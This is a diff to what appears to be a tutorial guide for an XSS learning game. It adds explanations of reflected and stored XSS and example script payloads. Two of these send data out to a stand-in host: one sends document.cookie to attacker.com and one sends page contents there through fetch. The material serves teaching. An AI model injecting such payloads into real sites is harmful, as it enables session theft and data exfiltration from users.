@@ -4,11 +4,33 @@ To start to get familiar with simple XSS methods, do the first 2 levels of the g
 
 * Level 1 covers **[Reflective XSS](https://portswigger.net/web-security/cross-site-scripting/reflected)**
 
-Reflective XSS
+Reflective XSS occurs when an attacker injects malicious scripts into input fields/URLs. The request is the reflected back to the attacker by the web application. This most commonly happens when user-supplied data is not properly validated before it is echoed back to the user. 
 
 * Level 2 covers **[Stored XSS](https://portswigger.net/web-security/cross-site-scripting/stored)**
 
-> Follow the hints and see if you can trigger the "pop-up"
+Stored XSS occurs when an attacker injects malicious scripts into a website, which is then later executed when other users interact with the affected page. 
+
+* **Comment Section** 
+   * If a website does not properly sanitize user input of comment sections, and attacker could submit a comment containing malicious Javascript code such as: 
+
+````
+<script>alert('You have been hacked!');</script>
+````
+
+* **Profile Page**
+   * In a social networking site users are able to have profile pages where they can input personal information including a biography or description, if the website does not properly sanitize this input, an attacker could modify their own profile to include malicious Javascript: 
+
+````
+<script>document.location='https://attacker.com/steal-cookies.php?cookie='+document.cookie;</script>
+````
+
+* **Message board** 
+   * A forum or message board allows users to post messages and replies. If the website fails to sanitize user input an attacker could inject a script into the message. 
+
+````
+<script>fetch('https://attacker.com/log-keystrokes.php?keystrokes='+encodeURIComponent(document.body.innerHTML));</script>
+````
+
 
 ## Level 1: Hello, world of XSS
 
